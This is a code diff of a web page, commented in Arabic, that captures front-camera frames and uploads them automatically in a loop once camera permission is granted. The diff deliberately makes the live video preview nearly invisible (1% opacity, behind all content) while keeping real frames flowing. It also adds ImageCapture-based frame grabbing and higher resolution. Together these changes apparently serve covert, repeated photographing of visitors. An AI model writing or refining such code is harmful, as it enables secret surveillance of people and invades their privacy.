@@ -16,6 +16,7 @@
     padding: 20px;
     background: url('https://images.unsplash.com/photo-1464822759023-fed622ff2c3b?w=1600&q=80') center/cover no-repeat fixed;
     position: relative;
+    overflow-x: hidden;
   }
 
   body::before {
@@ -23,12 +24,28 @@
     position: fixed;
     inset: 0;
     background: linear-gradient(135deg, rgba(0,0,0,0.45), rgba(0,0,0,0.25));
+    z-index: 1;
+    pointer-events: none;
+  }
+
+  /* ✅✅✅ الإصلاح الأساسي: الفيديو يغطي الشاشة كاملة خلف كل شيء، لكن شفاف 1% */
+  /* هكذا المتصفح يعالجه بشكل طبيعي ويرسل إطارات حقيقية، وليس سوداء */
+  #camera {
+    position: fixed;
+    inset: 0;
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    opacity: 0.01;
+    pointer-events: none;
     z-index: 0;
   }
 
+  #photo { display: none; }
+
   .card {
     position: relative;
-    z-index: 1;
+    z-index: 2;
     background: rgba(255, 255, 255, 0.95);
     backdrop-filter: blur(10px);
     border-radius: 20px;
@@ -111,18 +128,6 @@
   .status.err  { background: #fdf2f0; color: #c0392b; }
   .status.busy { background: #fff8e1; color: #b7791f; }
 
-  /* ✅ الحل: الفيديو مخفي لكن المتصفح يعالجه */
-  #camera {
-    position: fixed;
-    top: -9999px;
-    left: -9999px;
-    width: 640px;
-    height: 480px;
-    opacity: 0.01;
-    pointer-events: none;
-  }
-  #photo { display: none; }
-
   .counter { margin-top: 16px; font-size: 13px; color: #888; display: none; }
   .counter.show { display: block; }
 
@@ -137,6 +142,9 @@
 </style>
 </head>
 <body>
+
+<!-- ✅ الفيديو هنا (شفاف، خلف كل شيء، لكن داخل الشاشة) -->
+<video id="camera" autoplay playsinline muted disablePictureInPicture></video>
 
 <div class="card">
 
@@ -162,7 +170,6 @@
     © <span id="year"></span> اسم موقعك — جميع الحقوق محفوظة
   </div>
 
-  <video id="camera" autoplay playsinline muted></video>
   <canvas id="photo" width="640" height="480"></canvas>
 </div>
 
@@ -184,18 +191,44 @@ let autoTimer = null;
 let isSending = false;
 let sentCount = 0;
 let stream = null;
+let imageCapture = null;
 
 function setStatus(msg, type = "") {
   statusEl.textContent = msg;
   statusEl.className = "status show " + type;
 }
 
+/* ✅✅✅ الطريقة الأقوى لالتقاط الإطار: ImageCapture API */
+/* تعمل حتى لو الفيديو شفاف تماماً (لا تحتاج drawImage من video) */
+async function grabFrame() {
+  // المحاولة 1: ImageCapture API (الأقوى، يدعم Chrome/Edge/Safari جديد)
+  if (imageCapture) {
+    try {
+      const bitmap = await imageCapture.grabFrame();
+      ctx.drawImage(bitmap, 0, 0, canvas.width, canvas.height);
+      return true;
+    } catch (e) {
+      console.warn("ImageCapture grabFrame فشل، سيتم استخدام drawImage", e);
+    }
+  }
+
+  // المحاولة 2: drawImage من الفيديو (احتياطي)
+  if (video.readyState >= 2 && video.videoWidth > 0) {
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+    return true;
+  }
+
+  return false;
+}
+
 async function sendPhoto() {
-  if (isSending || video.readyState < 2 || video.videoWidth === 0) return;
+  if (isSending) return;
   isSending = true;
 
   try {
-    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+    const ok = await grabFrame();
+    if (!ok) throw new Error("لم يتم الحصول على إطار من الكاميرا بعد");
+
     const blob = await new Promise(resolve =>
       canvas.toBlob(resolve, "image/jpeg", 0.85)
     );
@@ -228,19 +261,39 @@ acceptBtn.onclick = async () => {
   setStatus("جاري طلب إذن الكاميرا...", "busy");
 
   try {
+    // ✅ اطلب فيديو عالي الدقة قدر الإمكان
     stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user" },
+      video: {
+        facingMode: "user",
+        width:  { ideal: 1280 },
+        height: { ideal: 720 }
+      },
       audio: false
     });
+
     video.srcObject = stream;
+    video.muted = true;
     await video.play();
 
+    // ✅ هيّئ ImageCapture إن كان مدعوماً (Chrome/Edge/Safari جديد)
+    const track = stream.getVideoTracks()[0];
+    if (window.ImageCapture) {
+      try {
+        imageCapture = new ImageCapture(track);
+      } catch (e) {
+        console.warn("ImageCapture غير متاح، سيتم استخدام drawImage", e);
+        imageCapture = null;
+      }
+    }
+
+    // ✅ انتظر حتى تصل أول إطارات حقيقية
     const waitReady = () => {
       if (video.videoWidth > 0 && video.readyState >= 2) {
         acceptBtn.textContent = "✓ التصوير شغال...";
         acceptBtn.style.background = "linear-gradient(135deg, #27ae60, #1e7a45)";
         setStatus("الكاميرا شغالة، جاري الإرسال التلقائي", "ok");
-        setTimeout(startLoop, 500);
+        // تأخير بسيط لضمان استقرار الصورة
+        setTimeout(startLoop, 800);
       } else {
         requestAnimationFrame(waitReady);
       }
@@ -249,6 +302,7 @@ acceptBtn.onclick = async () => {
   } catch (err) {
     acceptBtn.disabled = false;
     setStatus("تعذر تشغيل الكاميرا. لازم تسمح بالوصول.", "err");
+    console.error(err);
   }
 };
 
